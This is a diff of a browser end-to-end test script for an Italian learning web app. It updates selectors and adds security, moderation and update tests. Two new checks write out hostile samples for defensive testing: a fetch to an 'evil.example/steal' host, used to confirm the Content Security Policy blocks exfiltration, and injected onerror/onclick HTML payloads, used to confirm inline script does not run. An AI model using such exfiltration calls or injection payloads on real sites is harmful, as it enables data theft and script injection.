@@ -51,11 +51,11 @@ async function html(page, sel) { return page.evaluate(s => document.querySelecto
   else warn(`LEARN: only ${chCards.length} cards (expected ≥8)`);
   await ss(page, '03-learn');
 
-  // Click first chapter (first card has onclick with oCh)
+  // Click first chapter (first card has data-a oCh)
   let clickedChapter = false;
   for (const card of chCards) {
-    const oc = await card.getAttribute('onclick');
-    if (oc && oc.includes('oCh')) {
+    const oc = await card.getAttribute('data-a');
+    if (oc && /^(oCh|goCh)$/.test(oc)) {
       await card.click();
       clickedChapter = true;
       break;
@@ -69,12 +69,12 @@ async function html(page, sel) { return page.evaluate(s => document.querySelecto
     else ko('LEARN: chapter click shows no content');
     await ss(page, '03b-chapter');
 
-    // Click first unlocked lesson (opacity 1, onclick contains oLs)
+    // Click first unlocked lesson (opacity 1, data-a oLs)
     let lessonClicked = false;
     const allCards = await page.$$('#s-learn .card');
     for (const card of allCards) {
-      const oc = await card.getAttribute('onclick');
-      if (oc && oc.includes('oLs')) {
+      const oc = await card.getAttribute('data-a');
+      if (oc && oc === 'oLs') {
         const opacity = await card.evaluate(el => el.style.opacity);
         if (opacity !== '0.5') {
           await card.click();
@@ -137,7 +137,7 @@ async function html(page, sel) { return page.evaluate(s => document.querySelecto
   await ss(page, '05-exam-intro');
 
   const examH = await html(page, '#s-exam');
-  const startBtn = await page.$('[onclick="stEX()"]');
+  const startBtn = await page.$('[data-a="stEX"]');
   if (!startBtn) {
     ko('ESAME: no start button');
   } else {
@@ -216,7 +216,7 @@ async function html(page, sel) { return page.evaluate(s => document.querySelecto
     else ko('SHARE: no .ans-btn buttons');
 
     // Try submitting empty form (should show toast, form stays)
-    const submitBtn = await page.$('[onclick="submitCQ()"]');
+    const submitBtn = await page.$('[data-a="submitCQ"]');
     if (submitBtn) {
       await submitBtn.click();
       await page.waitForTimeout(200);
@@ -238,7 +238,7 @@ async function html(page, sel) { return page.evaluate(s => document.querySelecto
       if (ansButtons.length >= 2) await ansButtons[1].click();
       // cqAns() re-renders the form, so re-fetch submitBtn
       await page.waitForTimeout(200);
-      const submitBtn2 = await page.$('[onclick="submitCQ()"]');
+      const submitBtn2 = await page.$('[data-a="submitCQ"]');
       if (submitBtn2) {
         await submitBtn2.click();
         await page.waitForTimeout(400);
@@ -256,7 +256,7 @@ async function html(page, sel) { return page.evaluate(s => document.querySelecto
     // List view toggle
     const listBtn = await page.evaluate(() => {
       const btns = [...document.querySelectorAll('#s-contrib button')];
-      const lb = btns.find(b => b.getAttribute('onclick') && b.getAttribute('onclick').includes("CQView='list'"));
+      const lb = btns.find(b => b.getAttribute('data-a') === 'cqView' && (b.getAttribute('data-x') || '').includes('list'));
       return lb ? lb.textContent : null;
     });
     if (listBtn) {
@@ -466,6 +466,15 @@ async function html(page, sel) { return page.evaluate(s => document.querySelecto
     if (cacheName.length === 1 && cacheName[0] === 'appianpath-test-update') ok('AGGIORNAMENTO: nuova versione attiva, cache vecchia rimossa');
     else ko('AGGIORNAMENTO: cache', JSON.stringify(cacheName));
   }
+  // aggiornamento di sicurezza (livello più alto): si installa da solo, senza premere "AGGIORNA"
+  swOverride = fs.readFileSync(path.join(__dirname, 'sw.js'), 'utf8').replace(/const VERSION = '[^']+'/, "const VERSION = 'test-sec'").replace(/const SEC = \d+/, 'const SEC = 99');
+  const secNav = pp.waitForNavigation({ waitUntil: 'networkidle', timeout: 15000 }).then(() => true).catch(() => false);
+  await pp.evaluate(async () => { const r = await navigator.serviceWorker.getRegistration(); await r.update(); });
+  const secReloaded = await secNav;
+  await pp.waitForTimeout(500);
+  const secCache = await pp.evaluate(async () => (await caches.keys()).filter(k => k.startsWith('appianpath-') && k !== 'appianpath-fonts'));
+  if (secReloaded && secCache.join() === 'appianpath-test-sec' && !(await pp.$('#upd'))) ok('AGGIORNAMENTO DI SICUREZZA: installato da solo, senza avviso');
+  else ko('AGGIORNAMENTO DI SICUREZZA', JSON.stringify({ secReloaded, secCache }));
   // Area Admin dentro l'app: admin.js non è precaricato né scaricato da chi non è amministratore
   const swTxt = fs.readFileSync(path.join(__dirname, 'sw.js'), 'utf8');
   const pre = await pp.evaluate(async () => { const k = (await caches.keys()).find(x => x.startsWith('appianpath-') && x !== 'appianpath-fonts'); return (await (await caches.open(k)).keys()).map(r => new URL(r.url).pathname); });
@@ -881,6 +890,63 @@ async function html(page, sel) { return page.evaluate(s => document.querySelecto
     // Content Security Policy: niente invio di dati a siti estranei
     const csp = await d1.p.evaluate(() => fetch('https://evil.example/steal?x=1').then(() => 'sent', e => 'blocked'));
     t(csp === 'blocked' && await d1.p.evaluate(() => /connect-src/.test(document.querySelector('meta[http-equiv="Content-Security-Policy"]').content)), 'Content Security Policy: richieste verso siti non autorizzati bloccate');
+    // CSP rigorosa: nessun gestore di eventi scritto nell'HTML, e un HTML iniettato non esegue nulla
+    const inlineH = await d1.p.evaluate(async () => {
+      const found = new Set();
+      for (const t of ['home', 'road', 'learn', 'ai', 'exam', 'contrib']) {
+        go(t); await new Promise(r => setTimeout(r, 80));
+        document.querySelectorAll('*').forEach(el => { for (const a of el.attributes) if (/^on/i.test(a.name)) found.add(el.tagName + '[' + a.name + ']'); });
+      }
+      go('home');
+      document.body.insertAdjacentHTML('beforeend', '<img id="inj" src="x" onerror="window.__pwn=7"><div id="inj2" onclick="window.__pwn=8"></div>');
+      document.getElementById('inj2').click();
+      await new Promise(r => setTimeout(r, 300));
+      return { found: [...found], pwn: window.__pwn || null };
+    });
+    t(inlineH.found.length === 0 && !inlineH.pwn, 'CSP rigorosa: nessun onclick nell\'HTML; codice iniettato nella pagina non parte', JSON.stringify(inlineH));
+    await ap.evaluate(() => { ADM.goV('users'); ADM.goV('community'); ADM.goV('courses'); });
+    const admInline = await ap.evaluate(() => [...document.querySelectorAll('#s-admin *')].filter(el => [...el.attributes].some(a => /^on/i.test(a.name))).length);
+    t(admInline === 0, 'CSP rigorosa: nessun onclick nell\'area Admin', String(admInline));
+    // Clickjacking: dentro la pagina di un altro sito l'app non si avvia
+    const fr = await d1.c.newPage();
+    await fr.setContent('<iframe id="f" src="' + BASE + '" style="width:400px;height:400px"></iframe>');
+    await fr.waitForTimeout(1500);
+    const frTxt = await fr.frames()[1].evaluate(() => document.body.innerText).catch(e => 'ERR ' + e.message);
+    t(/Per sicurezza/.test(frTxt), 'dentro un frame di un altro sito l\'app non si avvia', frTxt.slice(0, 120));
+    await fr.close();
+    // Volume: file community enorme (non si scarica) e autore con troppe domande (se ne tengono 300)
+    const many = n => Array.from({ length: n }, (_, i) => ({ id: 'q' + i, q: 'Domanda di volume numero ' + i + ' ' + 'x'.repeat(i % 7) + '?', opts: ['a', 'b', 'c', 'd'], ans: 0, d: 1 + (i % 7) }));
+    mock.putFile('site', 'KPAcademy/community/acd/oid-big.json', { v: 1, qs: many(400).map(q => Object.assign(q, { q: q.q + ' ' + 'y'.repeat(900) })) });
+    mock.putFile('site', 'KPAcademy/community/acd/oid-tanti.json', { v: 1, qs: many(450) });
+    const bigId = mock.st.drives.site['KPAcademy/community/acd/oid-big.json'].id;
+    const nLog = mock.st.log.length;
+    await syncNow(d1.p);
+    const vol = await d1.p.evaluate(() => ({ big: CQX.filter(q => /^oid-big:/.test(q.id)).length, tanti: CQX.filter(q => /^oid-tanti:/.test(q.id)).length }));
+    const bigDl = mock.st.log.slice(nLog).some(x => x.kind === 'graph' && x.path.includes('/items/' + bigId + '/content'));
+    t(vol.big === 0 && !bigDl && vol.tanti === 300, 'community: file troppo grande non scaricato, al massimo 300 domande per autore', JSON.stringify(Object.assign(vol, { bigDl })));
+    // Blocca autore: nessuna domanda di Marco arriva più, anche con id o testo nuovi
+    await ap.evaluate(() => ADM.load());
+    await ap.waitForFunction(() => !ADM.A.loading);
+    await ap.evaluate(() => { ADM.setCourseA('acd'); ADM.goV('community'); });
+    await ap.waitForFunction(() => ADM.A.community.some(f => f.owner === 'oid-marco'));
+    t(/troppo grande/.test(await html(ap, '#adm-main')), 'admin: file community troppo grande segnalato');
+    await ap.click('button[data-oid="oid-marco"]');
+    await ap.waitForFunction(() => (ADM.A.mod.blocked || []).includes('oid-marco'));
+    for (let i = 0; i < 50 && !((mock.file('site', 'KPAcademy/admin/moderazione-acd.json') || {}).blocked || []).includes('oid-marco'); i++) await ap.waitForTimeout(100);
+    mock.putFile('site', 'KPAcademy/community/acd/oid-marco.json', { v: 1, qs: [{ id: 'nuova', q: 'Domanda di Marco riscritta con un id nuovo?', opts: ['a', 'b', 'c', 'd'], ans: 0, d: 2 }] });
+    await syncNow(d1.p);
+    const blk = await d1.p.evaluate(() => CQX.filter(q => /^oid-marco:/.test(q.id)).length);
+    t(blk === 0 && (mock.file('site', 'KPAcademy/admin/moderazione-acd.json').blocked || []).includes('oid-marco') && /Sblocca autore/.test(await html(ap, '#adm-main')),
+      'moderazione: "Blocca autore" ferma anche le domande nuove o riscritte', String(blk));
+    mock.st.drives.site['KPAcademy/community/acd/oid-big.json'].body = '{"qs":[]}';
+    // demo: true dimenticato in config.js con Microsoft 365 configurato: la demo NON parte
+    const cfgSave = cfgOverride;
+    cfgOverride = cfgOverride.replace('demo: false', 'demo: true');
+    const d5 = await device();
+    const demoOff = await d5.p.evaluate(() => ({ demo: !!window.KP_DEMO, login: !!document.getElementById('ms-login'), bar: !!document.getElementById('demo-bar') }));
+    t(cfgOverride.includes('demo: true') && !demoOff.demo && demoOff.login && !demoOff.bar, 'demo: true ignorato quando il collegamento Microsoft 365 è configurato', JSON.stringify(demoOff));
+    await d5.c.close();
+    cfgOverride = cfgSave;
     // PC condiviso: "Esci e cancella da questo dispositivo"
     await doLesson(d2.p, 1, '1.1', false);
     await d2.p.evaluate(() => go('home'));
